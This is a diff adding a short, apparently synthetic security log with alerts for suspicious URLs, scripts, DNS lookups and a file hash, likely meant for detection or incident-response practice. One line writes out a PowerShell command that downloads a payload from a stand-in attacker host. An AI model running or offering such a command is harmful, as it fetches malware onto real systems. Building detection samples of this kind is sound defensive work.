@@ -1,0 +1,12 @@
+
+2026-05-15 08:10:21 INFO VPN connection established from 172.16.0.25
+2026-05-15 08:12:02 WARN Suspicious URL accessed: http://credential-check.xyz/login
+2026-05-15 08:14:44 ALERT Possible encoded PowerShell detected:
+powershell Invoke-WebRequest http://evil-update.ru/payload.exe
+2026-05-15 08:16:33 INFO External DNS query to malicious-domain.ru
+2026-05-15 08:18:09 INFO File executed: updater.exe
+2026-05-15 08:19:47 WARN Batch script execution detected: cleanup.bat
+2026-05-15 08:21:18 INFO Connection attempt to 45.33.32.156
+2026-05-15 08:23:55 ALERT Suspicious VBS activity detected: login_script.vbs
+2026-05-15 08:25:40 INFO SHA256 detected:
+5e884898da28047151d0e56f8dc6292773603d0d6aabbdd38c16c4f3f9f1e4b2
